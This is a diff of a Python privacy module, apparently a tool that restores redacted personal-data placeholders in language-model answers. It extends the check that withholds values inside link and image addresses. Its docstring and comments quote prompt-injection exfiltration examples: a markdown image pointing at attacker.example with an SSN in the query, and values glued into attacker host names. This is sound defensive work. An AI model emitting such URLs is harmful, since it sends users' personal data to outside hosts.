@@ -39,23 +39,29 @@ Placeholders inside a link or image address are not restored (gap G1 in
 docs/threat-model.md): an injected ``![x](https://attacker.example/?d=<SSN_1>)``
 would otherwise become an image request that carries the real SSN as soon
 as the answer is rendered as markdown or HTML. They stay as placeholders and
-are reported as ``blocked``. ``restore_in_urls=True`` (or
+are reported as ``blocked``. The check looks at the text as the model wrote it
+and at the text with the real values in it, because a value can be a part of
+an address, too (``<IP_1>/?d=<SSN_1>``). ``restore_in_urls=True`` (or
 ``TAINTWARD_RESTORE_IN_URLS=1``) turns the check off.
 """
 
 from __future__ import annotations
 
+import bisect
 import contextlib
 import contextvars
 import hashlib
 import hmac
+import itertools
 import json
 import logging
+import os
 import re
 import string
 import threading
 import unicodedata
-from typing import Any, Iterator, Mapping
+from dataclasses import dataclass
+from typing import Any, Collection, Container, Iterable, Iterator, Mapping
 
 from taintward.core.doe import Sensitivity
 
@@ -146,41 +152,82 @@ _LABEL_SAFE = re.compile(r"[^A-Z0-9]+")
 # Known values shorter than this are not force-redacted by find_known: a two
 # letter value would match inside too many unrelated words.
 _MIN_KNOWN_LEN = 3
-# Every place where a known value may start: not inside a word.
-_KNOWN_AT = re.compile(rf"(?<![0-9A-Za-z])(?=(.{{{_MIN_KNOWN_LEN}}}))", re.DOTALL)
 _ALNUM = frozenset(string.digits + string.ascii_letters)
+_DIGITS = frozenset(string.digits)
+_SEPARATOR = re.compile(r"[\W_]")
+
+
+def _is_long(value: str) -> bool:
+    """With a space, a dash, an "@"... in it, this is not a part of a word by
+    chance: ``find_known`` also finds it with letters right next to it."""
+    return len(value) >= 6 and _SEPARATOR.search(value) is not None
+
+
+def _known_at(firsts: str) -> re.Pattern[str]:
+    """Every place where a known value may start: not inside a word, but for
+    long values. ``firsts``: the characters that these start with."""
+    inside = f"|(?=[{re.escape(firsts)}])" if firsts else ""
+    return re.compile(rf"(?:(?<![0-9A-Za-z]){inside})(?=(.{{{_MIN_KNOWN_LEN}}}))", re.DOTALL)
+
+
+_AROUND = 64  # characters around a value that decide whether find_known finds it
 
 # Link and image addresses (gap G1). A placeholder is inside one when
-# * the word it is part of starts a URL (a scheme, "www.", or a host written
-#   as "//host", "\\\\host" or "/\\host"),
-# * its line is a markdown reference definition ("[1]: ..."),
-# * it sits in a markdown link target or an HTML URL attribute that is still
-#   open. Those may hold spaces and may start on the next line, so the check
-#   looks back over the paragraph, not only the line,
+# * the word it is part of starts a URL: a scheme, "www.", or a host written
+#   as "//host", "\\\\host" or "/\\host". Browsers also take "https:host" and
+#   read "\\" as "/". A JSON text inside the text may write "/" as "\\/" or
+#   "\\u002f",
 # * the word before it holds a bare host and a path or query
 #   ("attacker.example/<SSN_1>"): chat apps turn such text into a link and
 #   often fetch it for a preview,
-# * it is glued to the host part of a word after it ("<SSN_1>.attacker.example",
-#   "<SSN_1>-x.evil.com", "<SSN_1>@evil.com"): the value would become part
-#   of a host name, which a DNS lookup of that name sends out.
+# * it is in an address in angle brackets ("<https://host/a b>"), a markdown
+#   link target or an HTML URL attribute that is still open. Those may hold
+#   spaces and may start on the next line; a blank line ends them,
+# * it is in the address of a markdown reference definition ("[1]: /a?b"),
+# * it is glued to a host name after it ("<SSN_1>.attacker.example",
+#   "<SSN_1>-x.evil.com", "<SSN_1>@evil.com"): a DNS lookup of that name
+#   would send the value to the owner of the domain. That needs two more
+#   parts: "<PERSON_1>.pdf" and "Hello <PERSON_1>.Thanks" are ordinary text.
+# The rules are for the text as the model wrote it and for the text with the
+# real values in it, see _in_links().
+# Every pattern reads the text once: none may go back over it per match.
 _URL_START = re.compile(
-    r"(?i)[a-z][a-z0-9+.\-]*://|\bwww\.|(?<![a-z])(?:mailto|data):"
-    r"""|(?:^|[=<("'\[])[/\\]{2}(?=[^\s/\\])""")
-_URL_ATTR = re.compile(
-    r"""(?i)\b(?:href|src|srcset|action|formaction|poster|background|cite|ping|data)"""
-    r"""\s*=\s*(["']?)""")
-_REF_DEF = re.compile(r"[ \t]{0,3}\[[^\]\n]+\]:[ \t]")
-_BARE_HOST = re.compile(
-    r"(?<![\w@.\-])(?:[a-z0-9](?:[a-z0-9\-]*[a-z0-9])?\.)+[a-z]{2,63}\.?(?::\d{1,5})?[/?#]",
-    re.I)
-# What may follow a placeholder that is part of a host name.
-_HOST_AFTER = re.compile(r"[a-z0-9\-]*[.@][a-z0-9]", re.I)
-# A tail that may still become _HOST_AFTER (a stream holds it back).
-_HOST_AFTER_PARTIAL = re.compile(r"[a-z0-9\-]*[.@]?", re.I)
-# Longest host name: a placeholder followed by this much host text is held.
-_HOST_HOLD = 256
+    r"[a-z0-9+.\-]://"
+    r"|(?<![a-z0-9+.\-])(?:(?:https?|wss?|ftp):(?=[^\s])|file:[/\\]{2})"
+    r"|(?<!\w)www\.|(?<![a-z])(?:mailto|data):"
+    r"|\\u00(?:2f|3a)"
+    r"""|(?:(?<![^ \t\n\xa0])|[=<("'\[])[/\\]{2,}(?=[^\s/\\"'])""", re.I)
+_BARE_HOST = re.compile(  # as its group 1: the end of the host is enough
+    r"(?<![\w.%+\-])[\w.%+\-]+@[\w.\-]+"  # a mail address, which is no host
+    r"|((?:[^\W_]\.(?:xn--[a-z0-9\-]+|[^\W\d_]{2,63})|(?<![^\W_])(?<![^\W_]\.)(?:\d{1,3}\.){3}\d{1,3})"
+    r"\.?(?::\d{1,5})?\\*[/?#])", re.I)
+_REF_DEF = re.compile(r"(?<![^\n])[ \t]{0,3}\[[^\]\n]{1,999}\]:[ \t]+[^\s]")  # Markdown has the same limit
+_ANGLE = re.compile(  # up to its ">", over a <SSN_1> in it
+    r"(<[ \t]*(?:[a-z][a-z0-9+.\-]*://|(?:https?|wss?|ftp):|file:[/\\]{2}|www\.|[/\\]{2,}))"
+    r"[^<>\n\\]*(?:(?:\\.|<[^<>\n]*>)[^<>\n\\]*)*", re.I)
+_MD_TARGET = re.compile(r"(\]\()[^)]*")
+_URL_ATTR_NAME = r"(?<!\w)(?:href|src|srcset|action|formaction|poster|background|cite|ping|data|style)"
+_URL_ATTR = re.compile(_URL_ATTR_NAME + r"""\s*=\s*(["']?)""", re.I)
+_URL_ATTR_AT_END = re.compile(_URL_ATTR_NAME + r"\s*=?\s*\Z", re.I)
+# "< " and then "https://host/a b>", "[1]: " and then "/a?b".
+_ADDRESS_NEXT = re.compile(
+    r"<[ \t]*\Z|(?<![^\n])(?:[ \t]{0,3}\[[^\]\n]{0,999}(?:\]:?[ \t]*)?|[ \t]{1,3})\Z")
+# "<https://host/a <b" and then ">c": _ANGLE goes on.
+_ANGLE_REST = re.compile(r"(?:<[^<>\n]*|\\)?\Z")
+# A placeholder in a tag does not end it: its value takes the place of the "<" and ">".
+_IN_TAG = r"<\s*[a-z][\w \-\\]*\d\s*\\?>"
+_TAG = re.compile(  # an HTML tag up to its ">"; one in quotes does not end it
+    rf"""<[a-z][^<>"']*(?:(?:"[^"]*(?:"|\Z)|'[^']*(?:'|\Z)|{_IN_TAG})[^<>"']*)*""", re.I)
+_UNQUOTED = re.compile(rf"[^\s<>]*(?:(?:{_IN_TAG}|<)[^\s<>]*)*", re.I)  # an attribute's value
+_WORD_END = re.compile(r"[ \t\n]")
 _BLANK_LINE = re.compile(r"\n[ \t]*\n")
-_URL_LOOKBACK = 2000
+# What follows a placeholder that is part of a host name, or of a mail address.
+_HOST_AFTER = re.compile(r"[\w\-]*\.[\w\-]+\.[\w\-]")
+_MAIL_AFTER = re.compile(r"[\w.%+\-]*@\w")
+# A tail that may still become one of them (a stream holds it back).
+_AFTER_PARTIAL = re.compile(r"[\w.%+\-]*@?")
+# Longest host name: no more text than this after a placeholder matters.
+_HOST_MAX = 256
 
 
 def restore_in_urls_default() -> bool:
@@ -188,36 +235,145 @@ def restore_in_urls_default() -> bool:
     return env_flag("TAINTWARD_RESTORE_IN_URLS", False)
 
 
+def _link_spans(text: str) -> tuple[list[int], list[int]]:
+    """The addresses in one paragraph: where each starts, in order, and how
+    far the ones up to it reach."""
+    def end_of(pattern: re.Pattern, pos: int) -> int:
+        m = pattern.search(text, pos)
+        return m.start() if m else len(text)
+
+    spans: list[tuple[int, int]] = []
+    urls = [m.end() for m in _URL_START.finditer(text)]
+    for found in (urls, (m.end() for m in _BARE_HOST.finditer(text) if m[1]),
+                  (m.end() for m in _REF_DEF.finditer(text))):
+        end = -1
+        for start in found:
+            if start > end:  # else in the same word as the one before
+                end = end_of(_WORD_END, start)
+                spans.append((start, end))
+    spans += [(m.end(1), m.end()) for m in _ANGLE.finditer(text)]
+    spans += [(m.end(1), m.end()) for m in _MD_TARGET.finditer(text)]
+    tags = _TAG.finditer(text)
+    tag, unquoted_end = next(tags, None), -1
+    for m in _URL_ATTR.finditer(text):
+        while tag is not None and tag.end() <= m.start():
+            tag = next(tags, None)
+        in_tag = tag is not None and tag.start() < m.start()
+        start, quote = m.end(), m.group(1)
+        if quote:
+            end = text.find(quote, start)
+            end = len(text) if end < 0 else end
+            if not in_tag:  # data="..." in code: only a value with a URL in it
+                i = bisect.bisect_left(urls, start)
+                start = urls[i] if i < len(urls) else len(text) + 1
+        elif in_tag and start > unquoted_end:
+            m_value = _UNQUOTED.match(text, start)  # matches always, maybe nothing
+            end = unquoted_end = m_value.end() if m_value else start
+        else:
+            continue
+        if start <= end:
+            spans.append((start, end))
+    spans.sort()
+    return [s for s, _ in spans], list(itertools.accumulate((e for _, e in spans), max))
+
+
+def _open_at_end(text: str) -> bool:
+    """May an address or a tag that starts in ``text`` (which ends with a
+    line break or a space) go on after it?"""
+    parts = itertools.chain(_MD_TARGET.finditer(text), _TAG.finditer(text))
+    values = (m for m in _URL_ATTR.finditer(text) if m.group(1))
+    last_word = max(0, len(text.rstrip()) - 20)
+    return (any(m.end() == len(text) for m in parts)
+            or any(_ANGLE_REST.match(text, m.end()) for m in _ANGLE.finditer(text))
+            or any(text.find(m.group(1), m.end()) < 0 for m in values)
+            or _URL_ATTR_AT_END.search(text, last_word) is not None
+            or _ADDRESS_NEXT.search(text, text.rfind("\n", 0, last_word + 1) + 1) is not None)
+
+
+def _still_needed(text: str) -> str:
+    """``text`` without the start that no link of the text after it is in. At
+    least _AROUND characters stay, for a look at what is next to a value."""
+    end = len(text) - _AROUND
+    start = 0
+    for m in _BLANK_LINE.finditer(text, 0, max(0, end)):
+        start = m.end()
+    line = text.rfind("\n", start, max(start, end)) + 1
+    if line and not _open_at_end(text[start:line]):
+        start = line
+    word = text.rfind(" ", start, max(start, end))
+    if word > start and not _open_at_end(text[start:word + 1]):
+        return "." + text[word:]  # a dot: this is not the start of a line
+    return text[start:]
+
+
+class _Links:
+    """Which parts of a text are inside a link or image address (gap G1).
+    Reads only the paragraphs it is asked about, each of them once."""
+
+    def __init__(self, text: str) -> None:
+        self._text = text
+        self._starts = [0, *(m.end() for m in _BLANK_LINE.finditer(text))]
+        self._ends = [*(m.start() for m in _BLANK_LINE.finditer(text)), len(text)]
+        self._spans: dict[int, tuple[list[int], list[int]]] = {}
+
+    def inside(self, pos: int, end: int | None = None, *, mail: bool = True) -> bool:
+        """Is position ``pos`` inside an address? ``end`` is where the
+        placeholder that starts at ``pos`` ends: the text after it is checked
+        too (part of a host name or, with ``mail``, of a mail address)."""
+        if end is not None and (_HOST_AFTER.match(self._text, end, end + _HOST_MAX)
+                                or mail and _MAIL_AFTER.match(self._text, end, end + _HOST_MAX)):
+            return True
+        n = bisect.bisect_right(self._starts, pos) - 1
+        base = self._starts[n]
+        if n not in self._spans:
+            self._spans[n] = _link_spans(self._text[base:self._ends[n]])
+        starts, reach = self._spans[n]
+        i = bisect.bisect_right(starts, pos - base) - 1
+        return i >= 0 and reach[i] >= pos - base
+
+
 def in_url(text: str, pos: int, end: int | None = None) -> bool:
     """Is position ``pos`` of ``text`` inside a link or image address? ``end``
     is where the placeholder that starts at ``pos`` ends: the text after it
     is checked too (part of a host name)."""
-    if end is not None and _HOST_AFTER.match(text, end):
-        return True
-    head = text[max(0, pos - _URL_LOOKBACK):pos]
-    line = head[head.rfind("\n") + 1:]
-    word = line[max(line.rfind(" "), line.rfind("\t")) + 1:]
-    if _URL_START.search(word) or _REF_DEF.match(line) or _BARE_HOST.search(word):
-        return True
-    # The paragraph so far: a blank line ends a link target or an HTML tag.
-    para = head
-    for blank in _BLANK_LINE.finditer(head):
-        para = head[blank.end():]
-    i = para.rfind("](")
-    if i >= 0 and ")" not in para[i + 2:]:
-        return True
-    attr = None
-    for attr in _URL_ATTR.finditer(para):
-        pass
-    if attr is None:
-        return False
-    rest = para[attr.end():]
-    if attr.group(1):
-        return attr.group(1) not in rest
-    # No quote (src=//host/x): only inside an open tag, up to the next space.
-    tag = para.rfind("<", 0, attr.start())
-    return (tag >= 0 and para[tag + 1:tag + 2].isalpha() and ">" not in para[tag:attr.start()]
-            and not re.search(r"[\s>]", rest))
+    return _Links(text).inside(pos, end)
+
+
+def _in_links(text: str, edits: list[tuple[int, int, str]], before: str = "", shown: str | None = None) -> set[int]:
+    """Which of the ``edits`` (a placeholder and its real value) are in a link
+    or image address (gap G1)? The positions where they start.
+
+    A real value can be a part of the address, too: "<IP_1>/?d=<SSN_1>",
+    "<SSN_1>.<PERSON_1>.com". So this looks at the text as the model wrote it,
+    and then at the text with the values that are not in a link in it, until
+    no more are found. ``before``: the text before ``text`` (a stream).
+    ``shown``: the same with its values (see ``_as_part``)."""
+    links = _Links(before + text)
+    found = {start for start, end, _ in edits if links.inside(len(before) + start, len(before) + end)}
+    for _ in range(5):
+        if len(found) == len(edits):
+            return found
+        out = [before if shown is None else shown]
+        places, size, at = [], len(out[0]), 0
+        for start, end, value in edits:
+            if start not in found:
+                out += (text[at:start], _as_part(value))
+                size += start - at
+                places.append((start, size, size + len(value)))
+                size, at = size + len(value), end
+        links = _Links("".join(out) + text[at:])
+        # Not the mail address: "<PERSON_1>-<EMAIL_1>" holds no host of anyone else.
+        more = {start for start, pos, end in places if links.inside(pos, end, mail=False)}
+        if not more:
+            return found
+        found |= more
+    return {start for start, _, _ in edits}
+
+
+def _as_part(value: str) -> str:
+    """``value`` for a look at the links around it. A space in it must not end
+    a link: when the value is in one, it is not put in, and the link goes on."""
+    return re.sub(r"\s", "\xa0", value)
 
 
 def label_for(entity_type: str | None, sensitivity: Sensitivity) -> str:
@@ -234,7 +390,7 @@ def label_for(entity_type: str | None, sensitivity: Sensitivity) -> str:
 class KnownSpan:
     """A detection-shaped span for a value the map already knows."""
 
-    __slots__ = ("entity_type", "start", "end", "score", "sensitivity")
+    __slots__ = ("entity_type", "start", "end", "score", "sensitivity", "level")
 
     def __init__(self, entity_type: str, start: int, end: int, sensitivity: Sensitivity):
         self.entity_type = entity_type
@@ -242,6 +398,7 @@ class KnownSpan:
         self.end = end
         self.score = 1.0
         self.sensitivity = sensitivity
+        self.level = 0  # see detect.Detection
 
     @property
     def is_sensitive(self) -> bool:
@@ -258,6 +415,60 @@ class _Entry:
         self.value = value
         self.entity_type = entity_type
         self.sensitivity = sensitivity
+
+    def stands_at(self, text: str, start: int, end: int) -> bool:
+        """The value is at this place of ``text``: is it the value, and not a
+        part of another word or number?
+
+        A model writes "<PERSON_1>s Auto" in German, or "SSN<SSN_1>", and gets
+        that back with the real value in it."""
+        before, after = text[start - 1:start], text[end:end + 1]
+        if before not in _ALNUM and after not in _ALNUM:
+            return True
+        if _is_long(self.value):
+            return not (before in _DIGITS and text[start] in _DIGITS or after in _DIGITS and text[end - 1] in _DIGITS)
+        return (self.entity_type == "PERSON" and self.value[0].isupper() and before not in _ALNUM
+                and after == "s" and text[end + 1:end + 2] not in _ALNUM)
+
+
+_KEY = os.urandom(32)
+
+
+def _hash_of(value: str, before: bytes = b"") -> bytes:
+    """The key is random, so nobody can find a short value again from its hash."""
+    return hashlib.blake2b(before + value.encode("utf-8", "surrogatepass"), digest_size=16, key=_KEY).digest()
+
+
+@dataclass(frozen=True)
+class Names:
+    """Which value has which placeholder at one point of a conversation. The
+    values are not in it, only a hash of each. With it, a later request gives
+    each value the same name again, and none of these names to another value
+    (see ``PlaceholderMap.go_on_from``)."""
+
+    of: dict[bytes, str]  # hash of a value -> name. The map adds to it later
+    starts: list[bytes]  # a hash of the first 1, 2, 3... of them
+    size: int  # so many of them belong to it
+    counts: dict[str, int]
+    first: int
+    reserved: frozenset[str]
+    weight: int  # about how many bytes it adds to the ones before it
+
+    def go_on_from(self, other: Names) -> bool:
+        """Do these start with all of the other ones?"""
+        n = other.size
+        return n <= self.size and (not n or self.starts[n - 1] == other.starts[n - 1])
+
+
+_MOST_LEARNED = 500  # characters of a value
+
+
+def _unescaped(text: str) -> str:
+    """A value the way it stands in JSON."""
+    try:
+        return str(json.loads(f'"{text}"')) if "\\" in text else text
+    except ValueError:
+        return text
 
 
 class PlaceholderMap:
@@ -286,6 +497,7 @@ class PlaceholderMap:
         self._by_value: dict[str, str] = {}
         self._by_placeholder: dict[str, _Entry] = {}
         self._counts: dict[str, int] = {}
+        self.first = 0  # numbers start behind this one, see start_after()
         # Placeholder names that were already in the input text (a document
         # about <SSN_1>): never given to a value, so restore leaves them as
         # they are. See reserve().
@@ -293,8 +505,19 @@ class PlaceholderMap:
         # The first characters of the known values -> the lengths of the values
         # that start with them, longest first. See find_known().
         self._known: dict[str, tuple[int, ...]] = {}
+        self._known_at = _known_at("")
+        self._firsts = ""  # see _known_at
         self._labels: set[str] = set()  # PERSON, SSN, ... of the placeholders so far
+        # See ``names()``. They can be older than this map (``go_on_from``).
+        self._names: dict[bytes, str] = {}
+        self._starts: list[bytes] = []
+        self._named = 0  # so many placeholders of this map are in them
+        self._weighed = 0
+        self._older: frozenset[str] = frozenset()
         self._vault = vault
+        self._loaded = vault is None  # see load()
+        # Placeholders from the vault whose value was not met in this run.
+        self.unmet: set[str] = set()
         self.tolerant = tolerant
         self.restore_in_urls = (restore_in_urls_default() if restore_in_urls is None
                                 else restore_in_urls)
@@ -317,13 +540,34 @@ class PlaceholderMap:
     # --- vault helpers -----------------------------------------------------
 
     def _hash(self, s: str) -> str:
-        return hmac.new(self._index_key, s.encode(), hashlib.sha256).hexdigest()
+        return hmac.new(self._index_key, s.encode("utf-8", "surrogatepass"), hashlib.sha256).hexdigest()
 
     def _vput(self, key: str, value: str) -> None:
         self._vault.put(self._prefix + key, value, ttl=self.ttl, subject=self.subject)
 
     def _vget(self, key: str) -> str | None:
         return self._vault.get(self._prefix + key)
+
+    def load(self) -> None:
+        """Read the values of the earlier runs of this conversation, so that
+        ``find_known`` finds them, too. Nothing else can find one that only
+        its key gave away, in a message that is not sent any more."""
+        with self._lock:
+            if self._loaded:
+                return
+            for label in filter(None, (self._vget("l") or "").split(",")):
+                for n in range(1, self._count(label) + 1):
+                    name = f"<{label}_{n}>"
+                    if name not in self._by_placeholder and self._load(name) is not None:
+                        self.unmet.add(name)
+            self._loaded = True
+
+    def _count(self, label: str) -> int:
+        """The highest number that the vault has for this kind of value."""
+        try:
+            return int(self._vget("n:" + label) or 0)
+        except ValueError:
+            return 0
 
     def _load(self, placeholder: str) -> _Entry | None:
         """Read one placeholder entry from the vault into memory."""
@@ -346,6 +590,9 @@ class PlaceholderMap:
         if n >= _MIN_KNOWN_LEN and n not in self._known.get(start, ()):
             # A new tuple, not a change in place: find_known takes no lock.
             self._known[start] = tuple(sorted((*self._known.get(start, ()), n), reverse=True))
+        if _is_long(entry.value) and entry.value[0] not in self._firsts:
+            self._firsts += entry.value[0]
+            self._known_at = _known_at(self._firsts)
 
     # --- public API --------------------------------------------------------
 
@@ -355,25 +602,29 @@ class PlaceholderMap:
         with self._lock:
             ph = self._by_value.get(value)
             if ph is not None:
+                self.unmet.discard(ph)
                 return ph
             if self._vault is not None:
                 ph = self._vget("i:" + self._hash(value))
                 if ph is not None and self._load(ph) is not None:
                     return ph
+            entry = _Entry(value, entity_type or "", sensitivity)
+            ph = self._names.get(_hash_of(value)) if self._older else None
+            if ph in self._older and ph not in self._by_placeholder:
+                self._remember(ph, entry)
+                return ph
             label = label_for(entity_type, sensitivity)
             n = self._counts.get(label)
             if n is None and self._vault is not None:
-                try:
-                    n = int(self._vget("n:" + label) or 0)
-                except ValueError:
-                    n = 0
-            n = (n or 0) + 1
+                n = self._count(label)
+                labels = {label, *(self._vget("l") or label).split(",")}
+                self._vput("l", ",".join(sorted(labels)))
+            n = (n or self.first) + 1
             ph = f"<{label}_{n}>"
             while ph in self._by_placeholder or ph in self._reserved:  # never reuse a number
                 n += 1
                 ph = f"<{label}_{n}>"
             self._counts[label] = n
-            entry = _Entry(value, entity_type or "", sensitivity)
             self._remember(ph, entry)
             if self._vault is not None:
                 self._vput("p:" + ph, json.dumps(
@@ -381,6 +632,98 @@ class PlaceholderMap:
                 self._vput("i:" + self._hash(value), ph)
                 self._vput("n:" + label, str(n))
             return ph
+
+    def start_after(self, number: int) -> None:
+        """Number new values from ``number`` + 1, or higher. For a conversation
+        with earlier placeholders that this map does not know."""
+        with self._lock:
+            self.first = max(self.first, number)
+            for label, n in self._counts.items():
+                self._counts[label] = max(n, number)
+
+    def names(self) -> Names:
+        """Which value has which placeholder so far."""
+        with self._lock:
+            for name, entry in list(itertools.islice(self._by_placeholder.items(), self._named, None)):
+                self._add_name(_hash_of(entry.value), name)
+            self._named = len(self._by_placeholder)
+            size, new = len(self._names), len(self._names) - self._weighed
+            self._weighed = size
+            return Names(self._names, self._starts, size, dict(self._counts), self.first,
+                         frozenset(self._reserved), 300 + 200 * new)
+
+    def _add_name(self, value: bytes, name: str) -> None:
+        if value not in self._names:
+            self._names[value] = name
+            self._starts.append(_hash_of(name, (self._starts[-1] if self._starts else b"") + value))
+
+    def go_on_from(self, earlier: Iterable[Names]) -> bool:
+        """The conversation has answers in it from earlier requests, and the
+        model can still know the names of that time: ``earlier``, the newest
+        first. Values get them again. One that stood for two values stands for
+        none of them now, and neither does one that nobody could restore.
+        False: this map has given one of the names to another value, so the
+        request needs a map of its own."""
+        with self._lock:
+            mine, earlier = self.names(), list(earlier)
+            newer: list[Names] = []
+            found: dict[bytes, str] = {}
+            values: dict[str, bytes] = {}
+            taken: set[str] = set()
+            for names in earlier:
+                if any(n.go_on_from(names) for n in newer):
+                    continue
+                taken |= names.reserved
+                if mine.go_on_from(names):
+                    continue
+                newer.append(names)
+                for value, name in list(names.of.items())[:names.size]:
+                    if values.setdefault(name, value) != value:
+                        taken.add(name)
+                    found.setdefault(value, name)
+            for value, name in mine.of.items():
+                if name in taken or values.get(name, value) != value or found.get(value, name) != name:
+                    return False
+            for value, name in found.items():
+                if name not in taken:
+                    self._add_name(value, name)
+            self._older |= values.keys() - taken
+            for names in earlier:  # also of one without a value
+                self.start_after(names.first)
+                for label, n in names.counts.items():
+                    self._counts[label] = max(n, self._counts.get(label, self.first))
+                self.reserve_names(names.reserved)
+            return True
+
+    def forgot(self) -> bool:
+        """Has it names of earlier requests without the values?"""
+        return not self._older <= self._by_placeholder.keys()
+
+    def learn(self, wrote: str, gave: str) -> None:
+        """``gave`` is what the application got for ``wrote``, a text of the
+        model. Values of earlier requests stand in it in place of their names.
+        They count as ``unmet``: no message has given them away yet."""
+        at = end = 0
+        for m in PLACEHOLDER_RE.finditer(wrote):
+            at += m.start() - end
+            end = m.end()
+            after = wrote[end:end + 1]
+            name = _canonical(m)
+            for stop in range(at + 1, min(len(gave), at + _MOST_LEARNED) + 1):
+                if gave[stop:stop + 1] != after and after not in ("<", "&"):
+                    continue
+                value = next((v for v in (gave[at:stop], _unescaped(gave[at:stop]))
+                              if self._names.get(_hash_of(v)) == name), None)
+                if value is not None:
+                    break
+            else:
+                return
+            with self._lock:
+                if name in self._older and name not in self._by_placeholder:
+                    label = name[1:-1].rsplit("_", 1)[0]
+                    self._remember(name, _Entry(value, label, Sensitivity.PII))
+                    self.unmet.add(name)
+            at = stop
 
     def reserve(self, value: Any) -> None:
         """Mark the placeholder names already written in ``value`` (input
@@ -413,8 +756,16 @@ class PlaceholderMap:
                         found.update(f"<{label}_{int(digits[:k])}>"
                                      for k in range(1, len(digits) + 1))
         if found:
-            with self._lock:
-                self._reserved |= found - self._by_placeholder.keys()
+            self.reserve_names(found)
+
+    def reserve_names(self, names: Collection[str]) -> None:
+        """Give none of these placeholder names to a value (see ``reserve``)."""
+        with self._lock:
+            self._reserved |= set(names) - self._by_placeholder.keys() - self._older
+
+    def reserved_names(self) -> frozenset[str]:
+        with self._lock:
+            return frozenset(self._reserved)
 
     def lookup(self, placeholder: str) -> str | None:
         """Real value for a placeholder (any spacing/case variant), or None."""
@@ -431,30 +782,39 @@ class PlaceholderMap:
                 entry = self._load(canonical)
             return entry
 
-    def find_known(self, text: str) -> list[KnownSpan]:
+    def knows_any(self) -> bool:
+        """Is there a value that ``find_known`` can find?"""
+        if not self._loaded:
+            self.load()
+        return bool(self._known)
+
+    def find_known(self, text: str,
+                   only: Container[str] | None = None) -> list[KnownSpan]:
         """Spans of values this map already knows, found by exact match.
 
         Used together with the detector so a known value is redacted even
         where the detector would miss it (for example a bare name). Whole
-        words only, and the longest value where several start.
+        words only (but see ``_Entry.stands_at``), and the longest value where
+        several start. ``only``: the values of these placeholders.
 
         The time depends on the text, not on how many values are known: this
         runs on every string of a payload while the map grows."""
         out: list[KnownSpan] = []
-        if not self._known:
+        if not self.knows_any():
             return out
         end = 0
-        for m in _KNOWN_AT.finditer(text):
+        for m in self._known_at.finditer(text):
             lengths = self._known.get(m[1])
             start = m.start()
             if lengths is None or start < end:
                 continue
             for n in lengths:
                 stop = start + n
-                if stop > len(text) or text[stop:stop + 1] in _ALNUM:
+                if stop > len(text):
                     continue
-                e = self._by_placeholder.get(self._by_value.get(text[start:stop], ""))
-                if e is not None:
+                name = self._by_value.get(text[start:stop], "")
+                e = self._by_placeholder.get(name)
+                if e is not None and (only is None or name in only) and e.stands_at(text, start, stop):
                     out.append(KnownSpan(e.entity_type, start, stop, e.sensitivity))
                     end = stop
                     break
@@ -465,86 +825,178 @@ class PlaceholderMap:
 
         Unknown placeholders (for example ones the model invented) are left as
         they are, and so are placeholders inside a link or image address
-        (unless ``restore_in_urls``). A string that is a JSON object or array
-        (tool call arguments) is restored inside the parsed JSON, so a real
-        value with a quote or backslash stays valid JSON.
+        (unless ``restore_in_urls``). In a string of JSON the real values are
+        JSON-escaped, also when the JSON is only a part of ``text``. When
+        ``text`` is a JSON object or array, the rest stays as it is, but for a
+        space before each string where a link would go on into it.
 
-        ``before``: text that came before ``text`` (earlier stream chunks),
-        used only to see whether a placeholder continues a link address.
+        ``before``: text that came before ``text`` (earlier stream chunks): it
+        tells whether a placeholder continues a link address or a string of JSON.
         ``spaced=False``: do not restore "Person 1" style forms (a streamed
         answer, where the rest of the text is not known yet)."""
-        return self._restore_text(text, before, spaced=spaced)
-
-    def restore_json_fragment(self, text: str, before: str = "") -> str:
-        """Like ``restore_text``, for text that sits inside a JSON document
-        that is not complete yet (a streamed piece of tool call arguments):
-        the real value is JSON-escaped, so the arguments stay valid JSON."""
-        return self._replace_forms(text, _json_inner, before, spaced=False, in_json=True)
-
-    def _restore_text(self, text: str, before: str, *, spaced: bool) -> str:
         if not isinstance(text, str) or not text:
             return text
-        # JSON first: tool call arguments from some servers (Ollama) escape
-        # "<" as \u003c, so the raw string has no "<PERSON_1>" in it.
-        if text.lstrip()[:1] in ("{", "[") and ("\\u003c" in text or self._might_have(text)):
-            try:
-                parsed = json.loads(text)
-            except ValueError:
-                parsed = None
-            if isinstance(parsed, (dict, list)):
-                restored = self.restore(parsed)
-                if restored == parsed:
-                    return text  # nothing to restore: keep the original string
-                return json.dumps(restored, ensure_ascii=False)
-        return self._replace_forms(text, _plain, before, spaced=spaced)
+        # Text that goes on after ``before`` is no JSON document of its own.
+        if before or not self._is_json(text):
+            return _replace(text, _in_json(text, self._restorable(text, before, spaced=spaced), _JsonScan(before)))
+        return _replace(*self._json_plan(text, spaced=spaced))
 
-    def _replace_forms(self, text: str, encode, before: str, *, spaced: bool,
-                       in_json: bool = False) -> str:
-        """Replace the placeholder forms in ``text`` with ``encode(value)``.
+    def restore_json(self, text: str, *, spaced: bool = True) -> str:
+        """Like ``restore_text``, for JSON that a program reads and nobody
+        shows as text: tool call arguments, or an answer in a JSON format that
+        was asked for. A link then ends where its string ends."""
+        if not isinstance(text, str) or not text or not self._is_json(text):
+            return self.restore_text(text, spaced=spaced)
+        return _replace(*self._json_plan(text, spaced=spaced, shown=False))
 
-        ``spaced``: also restore "Person 1" style forms. That needs the
-        whole answer (see ``_spaced_ok``), so stream pieces never do it.
-        ``in_json``: ``text`` is part of a JSON document, so the link check
-        looks only at the JSON string the placeholder is in."""
-        if not isinstance(text, str) or not text or not self._might_have(text):
+    def restore_json_fragment(self, text: str, before: str = "") -> str:
+        """Like ``restore_json``, for a document that may not be complete (a
+        piece of tool call arguments)."""
+        if not isinstance(text, str) or not text:
             return text
-        tail = before[-2000:]
+        if before:
+            before = _JsonText(before[_json_string_start(before, len(before)):]).text
+        return _replace(*self._json_plan(text, before, shown=False))
+
+    def _json_plan(self, text: str, before: str = "", *, spaced: bool = False, shown: bool = True,
+                   ) -> tuple[str, list[_Edit]]:
+        """What restore changes in a JSON document, and the text it does that
+        in. ``shown``: as text, see ``_json_edits``."""
+        def plan(text: str) -> tuple[int, str, list[_Edit]]:
+            edits = self._json_edits(text, before, spaced=spaced, shown=shown)
+            return sum(new is None for _, _, new in edits), text, edits
+
+        best = plan(text)
+        if best[0]:  # '{"a":"https://ok.example/","b":"<SSN_1>"}': a space before each string ends most links
+            best = min(best, plan(_replace(text, self._json_spaces(text))), key=lambda p: p[0])
+        return best[1:]
+
+    def _json_edits(self, text: str, before: str = "", *, spaced: bool = False, shown: bool = True,
+                    level: int = 0) -> list[_Edit]:
+        """The placeholders in a JSON document to restore, each string on its
